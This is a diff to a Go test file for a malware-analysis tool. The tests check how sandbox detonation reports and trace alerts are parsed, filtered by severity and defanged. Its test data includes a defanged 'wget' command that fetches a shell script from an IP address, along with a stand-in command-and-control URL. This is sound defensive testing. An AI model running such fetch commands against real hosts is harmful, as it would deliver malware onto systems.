@@ -1,11 +1,14 @@
 package analyst
 
 import (
+	"encoding/json"
+	"fmt"
 	"net/http"
 	"os"
 	"path/filepath"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/harperaa/gideon/v3/internal/tracer"
 	"github.com/stretchr/testify/assert"
@@ -46,6 +49,42 @@ func TestAnalyst_ExplainsDetonation(t *testing.T) {
 	assert.Contains(t, prompt, "wget hxxp://198[.]51[.]100[.]9/x.sh")
 	_, static := a.results.Get(testSHA256)
 	assert.False(t, static, "it is kept apart from the static analysis")
+}
+
+func TestAnalyst_PassesTraceAlertsOn(t *testing.T) {
+	alert := func(rule, severity, title string, count int) string {
+		return fmt.Sprintf(`{"rule":%q,"severity":%q,"title":%q,"count":%d,"firstTs":"2026-01-01T12:00:00.5Z"}`, rule, severity, title, count)
+	}
+	withTrace := func(alerts ...string) string {
+		return strings.Replace(detonationJSON, `"status": "completed"`, `"trace": {"alerts": [`+strings.Join(alerts, ",")+`]}, "status": "completed"`, 1)
+	}
+	a, _, _ := testAnalyst(t, detonationConfig(t, withTrace(
+		alert("wx_mapping", "high", "Memory", 2),
+		alert("memfd_exec", "critical", "From http://c2.example/", 1),
+		alert("Bad Rule", "critical", "x", 1),
+		alert("other", "fatal", "x", 1),
+		alert("never", "high", "x", 0),
+	)), validReply)
+	event, err := a.analyzeDetonation(testSHA256)
+	require.NoError(t, err)
+	assert.Equal(t, "critical", event.MaxSeverity)
+	first := time.Date(2026, 1, 1, 12, 0, 0, 500_000_000, time.UTC)
+	assert.Equal(t, []tracer.Alert{
+		{Rule: "wx_mapping", Severity: "high", Title: "Memory", Count: 2, FirstTs: first},
+		{Rule: "memfd_exec", Severity: "critical", Title: "From hxxp://c2[.]example/", Count: 1, FirstTs: first},
+	}, event.Alerts)
+	data, err := json.Marshal(event)
+	require.NoError(t, err)
+	assert.Contains(t, string(data), `"Alerts":[{"rule":"wx_mapping","severity":"high","title":"Memory","count":2,"firstTs":"2026-01-01T12:00:00.5Z"}`)
+
+	a, _, _ = testAnalyst(t, detonationConfig(t, detonationJSON), validReply)
+	event, err = a.analyzeDetonation(testSHA256)
+	require.NoError(t, err)
+	assert.Empty(t, event.Alerts)
+	data, err = json.Marshal(event)
+	require.NoError(t, err)
+	assert.NotContains(t, string(data), "Alerts")
+	assert.NotContains(t, string(data), "MaxSeverity")
 }
 
 func TestAnalyst_RefusesBadDetonationReports(t *testing.T) {
